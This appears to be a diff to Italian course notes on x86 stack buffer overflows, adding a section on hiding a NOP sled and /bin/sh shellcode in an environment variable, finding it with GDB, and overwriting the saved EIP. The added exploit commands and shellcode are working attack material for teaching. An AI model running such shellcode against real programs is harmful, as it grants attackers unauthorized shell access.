@@ -12,6 +12,8 @@
 > [Binari ELF](/x86/abi/ELFs.md)
 >
 > [Chiamata di funzione _cdecl](/x86/abi/FunctionCall.md)
+>
+> [Debugging](/x86/Debugging.md)
 
 ## Introduzione
 In C, diverse funzioni standard riempono un buffer (un array) senza effettivamente controllarne le dimensioni e senza porre limiti sul numero di caratteri in input: `strcpy`, `strcat`, `fgets`, `gets`, `sprintf`, `scanf`, ecc.
@@ -495,7 +497,7 @@ INDIRIZZI ALTI
 
 INDIRIZZI BASSI
 ```
-Ovviamente si tratta di un metodo ad hoc per l'eseguibile da exploitare quindi le dimensioni del nop padding e l'indirizzo circa da sovrascrivere dipendono da caso per caso. Secondo comunque le assunzioni del corso, essendo disabilitato l'ASLR, l'indirizzo dell'ESP del `main` solitamente è circa lo stesso.
+Ovviamente si tratta di un metodo ad hoc per l'eseguibile da exploitare quindi le dimensioni del nop padding e l'indirizzo circa da sovrascrivere dipendono da caso per caso. [Secondo comunque le assunzioni del corso, essendo disabilitato l'ASLR](/Assumptions.md), l'indirizzo dell'ESP del `main` solitamente è circa lo stesso.
 
 Lo shellcode infine sarà una cosa simile:
 ```
@@ -509,7 +511,91 @@ d\x4e\x08\x8d\x56\x0c\xcd\x80\x31\xdb\x89\xd8\x40\xcd\x80\xe8\xdc\xff\xff\
 xff/bin/sh\xb8\xf6\xff\xbf(INDIRIZZOBUFFER)(INDIRIZZOBUFFER)...
 ```
 
+> **Punti di forza**: l'exploit è fattibile sia da remoto che in locale.
+> 
+> **Punti di debolezza**: il buffer deve essere grande a sufficienza, la memoria deve essere eseguibile e bisogna conoscere (all'incirca) l'indirizzo di memoria di buffer ed EIP salvato.
 ## Metodo alternativo 1: variabili d'ambiente
+Un metodo alternativo, nel caso in cui il buffer non sia grande a sufficienza da contenere lo shellcode, è quello di sfruttare un'area di memoria grande a piacere: le variabili d'ambiente. Queste vengono allocate a runtime all'avvio sullo stack, secondo lo schema sotto:
+```
+INDIRIZZI ALTI
+
+|----------------------| ------> INIZIO STACK
+|   variabili ambiente |
+|----------------------| 
+|   variabili ambiente |      
+|----------------------| <-----|
+|       envp[N]        |       |
+|----------------------|       |
+|       ...            |       |
+|----------------------|       |
+|       envp[0]        |-------|
+|----------------------|
+|       0x0000000      | NULL terminator
+|----------------------|
+|       argv[argc-1]   |
+|----------------------| 
+|       ...            |
+|----------------------|
+|      argv[0]         |
+|----------------------|
+|      argc            |
+|----------------------|
+         |
+     continuo stack
+
+INDIRIZZI BASSI
+```
+Quindi, allocando l'exploit come variabile d'ambiente (la chiamiamo `$EGG`) avremo il codice posizionato sullo stack e puntato da una variabile contenuta in `*envp[]`:
+```
+$ export EGG=`echo
+"\x90\x90\x90\x90\x90\x90\x90\x90\x90\x90\x90\x90\x90\x90\x90\x90\x90\x90\
+x90\x90\x90\x90\x90\x90\x90\x90\x90\x90\x90\x90\x90\x90\x90\x90\x90\x90\x9
+0\x90\x90\x90\x90\x90\x90\x90\x90\x90\x90\x90\x90\x90\x90\x90\x90\x90\x90\
+x90\x90\x90\x90\x90\x90\x90\x90\x90\x90\x90\x90\x90\x90\x90\x90\x90\x90\x9
+0\x90\x90\x90\x90\x90\x90\x90\x90\x90\x90\x90\x90\x90\x90\x90\x90\x90\x90\
+xeb\x1f\x5e\x89\x76\x08\x31\xc0\x88\x46\x07\x89\x46\x0c\xb0\x0b\x89\xf3\x8
+d\x4e\x08\x8d\x56\x0c\xcd\x80\x31\xdb\x89\xd8\x40\xcd\x80\xe8\xdc\xff\xff\
+xff/bin/sh"`
+# o come script:
+$ export EGG=`python2 -c 'print "\x90"*300 +
+"\xeb\x1f\x5e\x89\x76\x08\x31\xc0\x88\x46\x07\x89\x46\x0c\xb0\x0b\x89\xf3\
+x8d\x4e\x08\x8d\x56\x0c\xcd\x80\x31\xdb\x89\xd8\x40\xcd\x80\xe8\xdc\xff\xf
+f\xff/bin/sh"'`
+# verifica
+$ env
+```
+Runnando in GDB l'eseguibile da exploitare, è possibile identificare l'indirizzo di `$EGG` di fatto cercando direttamente il codice assembly e quindi trovando l'indirizzo dove inizia il nop sled (o **nop padding**). 
+
+Ottenuto l'indirizzo (immaginiamo 0xbffff730, sicuramente sarà un'indirizzo dello stack molto alto), il punto finale sarà proprio iniettare nel buffer questo indirizzo in modo che vada a sovrascrivere EIP:
+```
+$ python -c "print ‘\x30\xf7\xff\xbf’ * 100" | ./exploitable-program
+```
+Graficamente:
+```
+INDIRIZZI ALTI
+
+                |----------------------| 
+                |      shellcode       |
+            ^   |----------------------|
+            |   |       0x90909090     |      
+senso       |   |----------------------| 
+lettura     |   |     EGG=0x90909090   |       
+                |----------------------| <-----|  <- 0xbffff730
+                |       ...            |       |
+                |----------------------|       |
+                |   \x30\xf7\xff\xbf   |-------| 
+                |----------------------| <--------- ex EIP
+                |   \x30\xf7\xff\xbf   |
+                |----------------------|
+                |   \x30\xf7\xff\xbf   |
+                |----------------------| <--------- inizio buffer
+
+INDIRIZZI BASSI
+```
+
+> **Punti di forza**: non ci sono limiti sulla memoria e possiamo conoscere esattamente l'indirizzo dello shellcode.
+> 
+> **Punti di debolezza**: è fattibile solo in locale, la memoria deve essere eseguibile e $EGG potrebbe essere rimossa durante l'esecuzione.
 
 ## Metodo alternativo 2: return to libc
 
